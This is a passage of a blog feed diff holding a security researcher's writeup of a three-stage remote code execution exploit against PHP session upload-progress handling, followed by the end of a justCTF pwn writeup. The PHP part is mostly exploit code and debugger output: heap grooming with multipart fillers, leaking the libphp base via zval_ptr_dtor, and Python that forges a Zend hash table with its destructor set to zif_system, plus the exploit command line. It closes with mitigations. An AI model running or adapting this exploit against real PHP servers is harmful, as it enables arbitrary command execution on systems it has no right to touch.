+0x7f80bcea700c: <span class="s2">""</span>
+0x7f80bcea700d: <span class="s2">""</span>
+0x7f80bcea700e: <span class="s2">""</span>
+0x7f80bcea700f: <span class="s2">""</span>
+0x7f80bcea7010: <span class="s2">"/"</span>
+0x7f80bcea7012: <span class="s2">""</span>
+0x7f80bcea7013: <span class="s2">""</span>
+0x7f80bcea7014: <span class="s2">""</span>
+0x7f80bcea7015: <span class="s2">""</span>
+0x7f80bcea7016: <span class="s2">""</span>
+0x7f80bcea7017: <span class="s2">""</span>
+0x7f80bcea7018: <span class="s2">"Failed to read session data: files (path: /tmp)"</span>
+0x7f80bcea7048: <span class="s2">"w</span><span class="se">\3</span><span class="s2">51</span><span class="se">\0</span><span class="s2">05</span><span class="se">\2</span><span class="s2">05</span><span class="se">\2</span><span class="s2">33</span><span class="se">\3</span><span class="s2">00M</span><span class="se">\0</span><span class="s2">34</span><span class="se">\2</span><span class="s2">40p꼀</span><span class="se">\1</span><span class="s2">77"</span>
+0x7f80bcea7057: <span class="s2">""</span>
+0x7f80bcea7058: <span class="s2">""</span>
+...
+pwndbg&gt;
+</code></pre></div></div>
+
+<h1 id="stage-2">Stage 2</h1>
+
+<p>In stage 2 of the exploit, our end goal is to leak the <code class="language-plaintext highlighter-rouge">libphp</code> base. After stage 1 leaks the Zend heap address, stage 2 performs the same basic setup again, but instead of finding heap pointers, it arranges memory so the cookie reveals the address of a PHP library function.</p>
+
+<p>Again, a producer request is sent to create a stale session state, but I’m not going to go into that again.</p>
+
+<p>Afterward, the exploit sends a consumer request that sends 998 multipart values (again, this is specific to the build):</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">STAGE2_FILLERS</span><span class="p">):</span>
+    <span class="n">n</span> <span class="o">=</span> <span class="n">STAGE2_VALUE_LEN</span> <span class="k">if</span> <span class="n">i</span> <span class="o">==</span> <span class="n">STAGE2_TARGET</span> <span class="k">else</span> <span class="mi">1</span>
+    <span class="k">for</span> <span class="n">j</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">n</span><span class="p">):</span>
+        <span class="n">parts</span><span class="p">.</span><span class="n">append</span><span class="p">({</span>
+            <span class="s">"name"</span><span class="p">:</span> <span class="sa">f</span><span class="s">"a</span><span class="si">{</span><span class="n">i</span><span class="si">:</span><span class="mi">04</span><span class="n">d</span><span class="si">}</span><span class="s">[</span><span class="si">{</span><span class="n">j</span><span class="si">}</span><span class="s">]"</span><span class="p">,</span>
+            <span class="s">"data"</span><span class="p">:</span> <span class="p">(</span><span class="sa">b</span><span class="s">"z"</span> <span class="k">if</span> <span class="n">i</span> <span class="o">==</span> <span class="n">STAGE2_TARGET</span> <span class="k">else</span> <span class="sa">b</span><span class="s">"x"</span><span class="p">)</span> <span class="o">*</span> <span class="n">STAGE2_VALUE_LEN</span>
+        <span class="p">})</span>
+</code></pre></div></div>
+
+<p>As you can see in the loop, most entries are 16byte fields. However, at allocation 406 (a constant for this build), PHP creates 16 fields, each containing 16 z’s.</p>
+
+<p>I specifically changed the exploit to place z’s at the pre-defined offset so that it’s easier to find in a debugger, which helps with heap grooming to get the precise offset for the build. For example, if we set a debugger breakpoint after the second post request, we can then go looking for the specific area in memory containing z bytes (8 z bytes are 0x7a7a7a7a7a7a7a7a in hex - as per ASCII):</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; find 0x7f848d200000, 0x7f848d300000, 0x7a7a7a7a7a7a7a7a
+0x7f848d2b29a8
+0x7f848d2b29a9
+0x7f848d2b29aa
+0x7f848d2b29ab
+0x7f848d2b29ac
+0x7f848d2b29ad
+0x7f848d2b29ae
+0x7f848d2b29af
+0x7f848d2b29b0
+0x7f848d2b29d8
+0x7f848d2b29d9
+0x7f848d2b29da
+0x7f848d2b29db
+0x7f848d2b29dc
+0x7f848d2b29dd
+0x7f848d2b29de
+0x7f848d2b29df
+0x7f848d2b29e0
+0x7f848d2b2a08
+0x7f848d2b2a09
+0x7f848d2b2a0a
+...
+288 patterns found.
+</code></pre></div></div>
+<p>Then if we look a little before that in memory, we can see where the z’s start:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>pwndbg&gt; x/32xg 0x7f848d2b2928
+0x7f848d2b2928: 0x8a7044baf9e11200      0x00007f848d2b28d0
+0x7f848d2b2938: 0x0000000000000000      0x0000000000000010
+0x7f848d2b2948: 0x7878787878787878      0x7878787878787878
+0x7f848d2b2958: 0x6a7144baf9e1125e      0x0000001600000001
+0x7f848d2b2968: 0x0000000000000000      0x0000000000000010
+0x7f848d2b2978: 0x7878787878787878      0x7878787878787878 &lt;<span class="nt">--</span> x bytes
+0x7f848d2b2988: 0x2a7044baf9e11200      0x00007f848d2b2930
+0x7f848d2b2998: 0x0000000000000000      0x0000000000000010
+0x7f848d2b29a8: 0x7a7a7a7a7a7a7a7a      0x7a7a7a7a7a7a7a7a &lt;<span class="nt">--</span> beginning of z bytes
+0x7f848d2b29b8: 0x8a7044baf9e1125e      0x0000001600000001
+0x7f848d2b29c8: 0x0000000000000000      0x0000000000000010
+0x7f848d2b29d8: 0x7a7a7a7a7a7a7a7a      0x7a7a7a7a7a7a7a7a
+0x7f848d2b29e8: 0x4a7044baf9e11200      0x00007f848d2b2990
+0x7f848d2b29f8: 0x0000000000000000      0x0000000000000010
+0x7f848d2b2a08: 0x7a7a7a7a7a7a7a7a      0x7a7a7a7a7a7a7a7a
+0x7f848d2b2a18: 0x2a7044baf9e1125e      0x0000001600000001
+pwndbg&gt; 
+</code></pre></div></div>
+
+<p>You can see in this printout precisely where the fillers (noted as x bytes) end and where the z’s begin. Since this isn’t a pure C-style string but instead Zend/PHP objects, they are spaced 0x30 bytes apart because PHP stores each 16-byte value inside a Zend string allocation with metadata:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>0x...29a8: zzzzzzzzzzzzzzzz
+0x...29b8: allocator/Zend metadata
+0x...29d8: zzzzzzzzzzzzzzzz
+</code></pre></div></div>
+
+<p>The bytes before and after the Z’s are Zend string metadata and allocator padding. Specifically, the ‘z’ region begins at each string’s <code class="language-plaintext highlighter-rouge">val</code> field after the 24byte header. The other values are stuff like gc/reference information, hash state, lenght fields etc. I’m really not sure and can’t be bothered to research it further.</p>
+
+<p>The consumer also sets the following parts in the multipart request:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">parts</span> <span class="o">=</span> <span class="p">[</span>
+    <span class="p">{</span><span class="s">"name"</span><span class="p">:</span> <span class="s">"PHPSESSID"</span><span class="p">,</span> <span class="s">"data"</span><span class="p">:</span> <span class="n">SID</span><span class="p">},</span>
+    <span class="p">{</span><span class="s">"name"</span><span class="p">:</span> <span class="s">"PHP_SESSION_UPLOAD_PROGRESS"</span><span class="p">,</span> <span class="s">"data"</span><span class="p">:</span> <span class="sa">b</span><span class="s">"pwn"</span><span class="p">},</span>
+<span class="p">]</span>
+</code></pre></div></div>
+
+<p>These fields make the new request enter the same upload-progress/session code path:</p>
+<ul>
+  <li>PHPSESSID supplies the session ID PHP should use (same as before)</li>
+  <li>PHP_SESSION_UPLOAD_PROGRESS is PHP’s special upload-progress field name whose presence activates the session upload-progress callback while PHP parses the multipart upload.</li>
+</ul>
+
+<p>Together, they make PHP initialize/use session upload-progress state during request parsing, before index.php runs. b”pwn” is just an arbitrary progress value here.</p>
+
+<h2 id="how-this-leaks-libphp-base">How this leaks libphp base</h2>
+
+<p>During the OOM bailout, we get a cookie with leaked heap values again, just like in part 1 of the exploit, so I’m not going to get into that again. Where the logic differs here is how the libphp base is retrieved from the cookie values.</p>
+
+<p>The <code class="language-plaintext highlighter-rouge">libphp_base_from_cookie()</code> function assumes the cookie begins with a leaked 16-byte structure. It extracts the pointer beginning at cookie offset 8 (<code class="language-plaintext highlighter-rouge">ptr = int.from_bytes(raw[8:16], "little")</code>). The specific identifiers we’re looking for are <code class="language-plaintext highlighter-rouge">nNextFreeElement</code> and <code class="language-plaintext highlighter-rouge">pDestructor</code> (PHP’s object destructor function), which will come into play in stage 3 (we’ll get to that later). However, the specific offset we are looking for (the one with a known static offset from base) is <code class="language-plaintext highlighter-rouge">zval_ptr_dtor</code>. This is one of the values we manually looked up earlier in the writeup (see the sub-chapter “Retrieving constants for other builds”). <code class="language-plaintext highlighter-rouge">zval_ptr_dtor</code> is just <a href="https://www.phpinternalsbook.com/php5/zvals/memory_management.html">PHP’s internal cleanup function</a>, which decrements the object’s reference count and destroys the value when no references remain (a fairly standard object “retirement”).</p>
+
+<p>The well-know, previously discovered offset for <code class="language-plaintext highlighter-rouge">zval_ptr_dtor</code> is: <code class="language-plaintext highlighter-rouge">DTOR_OFFSET = 0x65EB60</code>. The parsing function then does some basic validation to check that the pointer resembles a real user-space address and that the pointer’s low 12 bits match the known symbol offset:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">if</span> <span class="p">(</span><span class="n">ptr</span> <span class="o">&amp;</span> <span class="mh">0xFFF</span><span class="p">)</span> <span class="o">!=</span> <span class="p">(</span><span class="n">dtor_offset</span> <span class="o">&amp;</span> <span class="mh">0xFFF</span><span class="p">):</span>
+    <span class="k">return</span> <span class="mi">0</span>
+</code></pre></div></div>
+
+<p>Therefore, ta-daa, we can get the libphp base by simply subtracting the <code class="language-plaintext highlighter-rouge">DTOR_OFFSET</code> from the leaked pointer, which gives us our desired <code class="language-plaintext highlighter-rouge">libphp.so</code> base :D.</p>
+
+<h1 id="stage-3">Stage 3</h1>
+
+<p>Here we get to the fun part :). The end goal of stage 3 is to achieve RCE by calling PHPs <code class="language-plaintext highlighter-rouge">system()</code> (or rather <code class="language-plaintext highlighter-rouge">zif_system()</code>) function, which will allow us to execute arbitrary commands. The way we do this is by referencing PHPs <code class="language-plaintext highlighter-rouge">zif_system()</code> instead of the expected <code class="language-plaintext highlighter-rouge">pDestructor()</code> function when the object gets destroyed, which let’s us execute arbitrary code.</p>
+
+<p>Just like in the first 2 stages of this exploit, we create and send a consumer and producer request to once again produce a fresh dangling pointer to <code class="language-plaintext highlighter-rouge">PS(http_session_vars)</code> (I’m not going to get into this again).</p>
+
+<p>Then, we create the payload for the consumer request. The payload is defined separately in its own function <code class="language-plaintext highlighter-rouge">_payload(self, htdata: int, zif: int)</code>, which takes the two offsets discovered in stages 1 and 2 as arguments. It also uses the user specified <code class="language-plaintext highlighter-rouge">cmd</code> string, which is the command we wish to execute on the vulnerable system (we’ll get to that later). Due to heap grooming, the command is currently limited to 14 bytes, but I could extend that in the future, it would just require some effort to do some manual heap grooming again. For now, just to demonstrate RCE, 14 bytes should be enough.</p>
+
+<h2 id="the-payload">The payload</h2>
+
+<p>Because this part of the exploit is especially sensitive to precise placements and offsets, the exploit manually crafts the request byte-by-byte. I’m not going to show the entire payload (you can view it yourself in the source code), but I can give a quick sneak peek:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">def</span> <span class="nf">_payload</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">htdata</span><span class="p">:</span> <span class="nb">int</span><span class="p">,</span> <span class="n">zif</span><span class="p">:</span> <span class="nb">int</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">tuple</span><span class="p">[</span><span class="nb">bytes</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">]:</span>
+    <span class="n">cmd</span> <span class="o">=</span> <span class="bp">self</span><span class="p">.</span><span class="n">cmd</span>
+    <span class="n">ht</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mi">167</span><span class="p">)</span>
+
+    <span class="c1"># zend_array interpreted as the reference's array value
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;II"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x00</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">7</span><span class="p">)</span>                  <span class="c1"># gc: rc=1, IS_ARRAY
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;II"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x08</span><span class="p">,</span> <span class="mh">0x10</span><span class="p">,</span> <span class="mh">0xFFFFFFF8</span><span class="p">)</span>      <span class="c1"># flags, nTableMask
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x10</span><span class="p">,</span> <span class="n">htdata</span> <span class="o">+</span> <span class="mh">0x20</span><span class="p">)</span>          <span class="c1"># arData
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;II"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x18</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>                  <span class="c1"># nNumUsed, nNumOfElements
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;II"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x20</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># nTableSize, nInternalPointer
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x28</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                      <span class="c1"># nNextFreeElement
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x30</span><span class="p">,</span> <span class="n">zif</span><span class="p">)</span>                    <span class="c1"># pDestructor = zif_system
+</span>    <span class="p">...</span>
+</code></pre></div></div>
+
+<p>The payload function returns a byte buffer called <code class="language-plaintext highlighter-rouge">ht</code>, which is the forged PHP array/hash table. Its metadata includes a destructor callback (labeled <code class="language-plaintext highlighter-rouge">pDestructor</code>) and sets it to the previously (stage 2) recovered address of <code class="language-plaintext highlighter-rouge">zif_system</code> (or rather just <code class="language-plaintext highlighter-rouge">zif</code> here).</p>
+
+<p>This should go without saying, but this code does not construct a PHP array through PHP’s normal API. Instead, it writes bytes into <code class="language-plaintext highlighter-rouge">ht</code>, which are then interpreted as if they were a Zend array header when the vulnerable cleanup code reads the memory.</p>
+
+<p>Also, another quick intermission: the <code class="language-plaintext highlighter-rouge">&lt;II</code>, <code class="language-plaintext highlighter-rouge">&lt;Q</code>, and similar symbols you can see inside the <code class="language-plaintext highlighter-rouge">struct.pack_into()</code> lines specify the data types. For example, <code class="language-plaintext highlighter-rouge">&lt;I</code> is a 32bit unsigned integer and <code class="language-plaintext highlighter-rouge">&lt;Q</code> is a 64-bit unsigned integer. This is done to stick to the exact layout Zend expects of its objects. The approximate HashTable struct is <a href="https://www.phpinternalsbook.com/php5/hashtables/basic_structure.html">defined as follows</a>:</p>
+<pre><code class="language-C">typedef struct _hashtable {
+    uint nTableSize;
+    uint nTableMask;
+    uint nNumOfElements;
+    ulong nNextFreeElement;
+    Bucket *pInternalPointer;
+    Bucket *pListHead;
+    Bucket *pListTail;
+    Bucket **arBuckets;
+    dtor_func_t pDestructor;
+    zend_bool persistent;
+    unsigned char nApplyCount;
+    zend_bool bApplyProtection;
+#if ZEND_DEBUG
+    int inconsistent;
+#endif
+} HashTable;
+</code></pre>
+
+<p>More sources are available <a href="https://github.com/php/php-src/blob/PHP-8.4/Zend/zend_hash.h">here</a> and <a href="https://github.com/php/php-src/blob/PHP-8.4/Zend/zend_types.h">here</a>. Please also keep in mind that the structure may change by PHP version.</p>
+
+<p>In this case we ignore the <code class="language-plaintext highlighter-rouge">Bucket</code> lines and let’s just focus on whats important: the <code class="language-plaintext highlighter-rouge">pDestructor = zif_system</code>. The hex values (such as the <code class="language-plaintext highlighter-rouge">0x30</code> before <code class="language-plaintext highlighter-rouge">zif</code>) just tell us at which offset inside the byte array to write the specified data (notice it’s all sequential).</p>
+
+<p>Once we’ve got the forged Zend array set up, we also need to make a forged Zend execution frame (<code class="language-plaintext highlighter-rouge">zend_execute_data</code>), which is needed for the function call (<code class="language-plaintext highlighter-rouge">pDestructor</code>). The execution frame tracks the current call’s state and instructions showing Zend where to find its arguments (relevant later for supplying our input). The code manually sets <code class="language-plaintext highlighter-rouge">e = 0x20</code> (after the bucket zval area) and then writes all values at offsets relative to that:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code>    <span class="c1"># Forged zend_execute_data at the bucket's zval address (htdata+0x20).
+</span>    <span class="c1"># zif_system() reads one string argument from here.
+</span>    <span class="n">e</span> <span class="o">=</span> <span class="mh">0x20</span>
+    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x00</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># opline
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x08</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># call
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x10</span><span class="p">,</span> <span class="n">zif</span><span class="p">)</span>                <span class="c1"># return_value
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x18</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># func
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x20</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># This.value
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;I"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x28</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># This.type_info
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;I"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x2C</span><span class="p">,</span> <span class="mi">1</span><span class="p">)</span>                  <span class="c1"># num_args = 1
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># prev_execute_data
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x38</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># symbol_table
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;I"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x40</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                  <span class="c1"># call_info
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x50</span><span class="p">,</span> <span class="n">htdata</span> <span class="o">+</span> <span class="mh">0x80</span><span class="p">)</span>      <span class="c1"># arg 1 value
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;I"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="n">e</span> <span class="o">+</span> <span class="mh">0x58</span><span class="p">,</span> <span class="mi">6</span><span class="p">)</span>                  <span class="c1"># arg 1: IS_STRING
+</span></code></pre></div></div>
+
+<p>This satisfies the expected PHP 8.4 <code class="language-plaintext highlighter-rouge">zend_execute_data</code> structure, which can be found <a href="https://github.com/php/php-src/blob/PHP-8.4/Zend/zend_compile.h">here - lines 615 through 625</a>:</p>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">struct</span> <span class="n">_zend_execute_data</span> <span class="p">{</span>
+	<span class="k">const</span> <span class="n">zend_op</span>       <span class="o">*</span><span class="n">opline</span><span class="p">;</span>           <span class="cm">/* executed opline                */</span>
+	<span class="n">zend_execute_data</span>   <span class="o">*</span><span class="n">call</span><span class="p">;</span>             <span class="cm">/* current call                   */</span>
+	<span class="n">zval</span>                <span class="o">*</span><span class="n">return_value</span><span class="p">;</span>     <span class="cm">/* THIS POINTER GETS SWAPPED OUT  */</span>
+	<span class="n">zend_function</span>       <span class="o">*</span><span class="n">func</span><span class="p">;</span>             <span class="cm">/* executed function              */</span>
+	<span class="n">zval</span>                 <span class="n">This</span><span class="p">;</span>             <span class="cm">/* this + call_info + num_args    */</span>
+	<span class="n">zend_execute_data</span>   <span class="o">*</span><span class="n">prev_execute_data</span><span class="p">;</span>
+	<span class="n">zend_array</span>          <span class="o">*</span><span class="n">symbol_table</span><span class="p">;</span>
+	<span class="kt">void</span>               <span class="o">**</span><span class="n">run_time_cache</span><span class="p">;</span>   <span class="cm">/* cache op_array-&gt;run_time_cache */</span>
+	<span class="n">zend_array</span>          <span class="o">*</span><span class="n">extra_named_params</span><span class="p">;</span>
+<span class="p">};</span>
+</code></pre></div></div>
+
+<p>And for the last part of the payload, we have the following:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code>    <span class="c1"># Forged zend_string holding the command.
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;II"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x80</span><span class="p">,</span> <span class="mi">1</span><span class="p">,</span> <span class="mh">0x106</span><span class="p">)</span>              <span class="c1"># gc: rc=1, IS_STRING
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x88</span><span class="p">,</span> <span class="mi">0</span><span class="p">)</span>                      <span class="c1"># h
+</span>    <span class="n">struct</span><span class="p">.</span><span class="n">pack_into</span><span class="p">(</span><span class="s">"&lt;Q"</span><span class="p">,</span> <span class="n">ht</span><span class="p">,</span> <span class="mh">0x90</span><span class="p">,</span> <span class="nb">len</span><span class="p">(</span><span class="n">cmd</span><span class="p">))</span>               <span class="c1"># len
+</span>    <span class="n">ht</span><span class="p">[</span><span class="mh">0x98</span><span class="p">:</span><span class="mh">0x98</span> <span class="o">+</span> <span class="nb">len</span><span class="p">(</span><span class="n">cmd</span><span class="p">)]</span> <span class="o">=</span> <span class="n">cmd</span>
+    <span class="n">ht</span><span class="p">[</span><span class="mh">0x98</span> <span class="o">+</span> <span class="nb">len</span><span class="p">(</span><span class="n">cmd</span><span class="p">)]</span> <span class="o">=</span> <span class="mi">0</span>
+</code></pre></div></div>
+
+<p>This just creates a Zend string inside the <code class="language-plaintext highlighter-rouge">ht</code> byte buffer that contains our attacker supplied command, which is then referenced during <code class="language-plaintext highlighter-rouge">zend_execute_data</code> (explained before).</p>
+
+<p>And this is pretty much it! Stage 3 of the exploit lastly sends the final multipart “consumer” request with the payload byte buffer in the “part/data” fields. When object creation fails due to OOM, and PHP attempts to destroy the object, it essentially calls <code class="language-plaintext highlighter-rouge">system(cmd)</code> instead of the object destructor, which lets us execute arbitrary code on the target.</p>
+
+<h2 id="proof-of-rce-and-how-to-reproduce">Proof of RCE (and how to reproduce)</h2>
+
+<p>Let’s briefly show the RCE in action. In order to do this, we will simply run the <code class="language-plaintext highlighter-rouge">id</code> command, which identifies the user, and save the output into a file called <code class="language-plaintext highlighter-rouge">proof.txt</code> in the containers root directory.</p>
+
+<p>First, let’s start the container and check the root directory:</p>
+
+<p><img src="/writeups//assets/images/php2shell_init_target_container.png" alt="Initial container setup" /></p>
+
+<p>As you can see, the file <code class="language-plaintext highlighter-rouge">proof.txt</code> (created in the compose file) is currently empty. Let’s now run the exploit: <code class="language-plaintext highlighter-rouge">python3 attacker/exploit.py --cmd 'id&gt;/proof.txt' --retries 5 --no-gdb -u http://127.0.0.1:8098/index.php</code></p>
+
+<p><img src="/writeups//assets/images/php2shell_run_exploit.png" alt="Running the exploit" /></p>
+
+<p>And after the exploit finished running, I tried reading the contents of <code class="language-plaintext highlighter-rouge">proof.txt</code> again, and now we can see that we achieved RCE with the www-data user, under which PHP is running.</p>
+
+<p><img src="/writeups//assets/images/php2shell_result_target_container.png" alt="Results" /></p>
+
+<h2 id="what-about-fastcgi-and-similar-instead-of-apache">What about FastCGI and similar instead of Apache?</h2>
+
+<p>I’ve seen this question pop up online, but unfortunately, the issue is in PHP’s request and session handling, so using FastCGI/PHP-FPM (or whatever else) instead of Apache <code class="language-plaintext highlighter-rouge">mod_php</code> should not make an affected PHP version safe. However, this proof of concept was tested against a specific Apache prefork + <code class="language-plaintext highlighter-rouge">mod_php</code> setup. Different SAPIs and worker lifecycles can change whether the same request sequence is exploitable. This specific exploit, however, obviously would not work on other setups.</p>
+
+<h1 id="how-to-mitigate-all-of-this">How to mitigate all of this</h1>
+
+<p>Finally, let’s get to a slightly more productive topic - mitigations :)</p>
+
+<p>The number 1 fix is obviously to upgrade PHP to a patched release or to apply your distribution’s patched package. All other mitigation steps might help, but will not resolve the core issue. As a temporary measure, on systems where upload progress is not needed, disable it with <code class="language-plaintext highlighter-rouge">session.upload_progress.enabled = Off</code> and set <code class="language-plaintext highlighter-rouge">display_errors</code> to disabled in order to limit information disclosure. These steps would prevent this specific exploit from working, but again, this is not a foolproof solution, so please don’t just set &amp; forget :)</p>
+
+<p>Anyways, this is about it for this writeup. It’s been a few weeks in the making (i’m slow), but it’s fun. See you presumably next year!</p>]]></content><author><name></name></author><category term="php" /><category term="cve" /><summary type="html"><![CDATA[Introduction]]></summary></entry><entry><title type="html">justCTF - Shellcode printer</title><link href="http://localhost:4000/writeups/justCTF-shellcode-printer/" rel="alternate" type="text/html" title="justCTF - Shellcode printer" /><published>2026-02-08T00:00:00+01:00</published><updated>2026-02-08T00:00:00+01:00</updated><id>http://localhost:4000/writeups/justCTF-shellcode-printer</id><content type="html" xml:base="http://localhost:4000/writeups/justCTF-shellcode-printer/"><![CDATA[<p>For my first real writeup on here, i’ve decided to document a pretty simple pwn challenge I solved a while ago at <a href="https://2025.justctf.team/">justCTF2025</a>.</p>
 
 <p>TL;DR: The challenge contains a simple format string vulnerability, which we can abuse to write arbitrary shellcode into a memory page in 2-byte chunks, which the binary then executes.</p>
 
@@ -313,4 +980,4 @@ just<span class="o">{</span>fake_flag<span class="o">}</span>
 </code></pre></div></div>
 
 <h2 id="conclusion">Conclusion</h2>
-<p>In conclusion, this was a pretty simple format string vulnerability challenge, and this writeup could have been a lot shorter, I just wanted to take my time with it and go into more detail :)</p>]]></content><author><name></name></author><category term="pwn" /><category term="format string" /><summary type="html"><![CDATA[For my first real writeup on here, i’ve decided to document a pretty simple pwn challenge I solved a while ago at justCTF2025.]]></summary></entry><entry><title type="html">init writeup</title><link href="https://www.urbansite.si/writeups/init-writeup/" rel="alternate" type="text/html" title="init writeup" /><published>2026-01-24T00:00:00+01:00</published><updated>2026-01-24T00:00:00+01:00</updated><id>https://www.urbansite.si/writeups/init-writeup</id><content type="html" xml:base="https://www.urbansite.si/writeups/init-writeup/"><![CDATA[<p>Just a sample post for testing :)</p>]]></content><author><name></name></author><category term="pwn" /><category term="test" /><summary type="html"><![CDATA[Just a sample post for testing :)]]></summary></entry></feed>
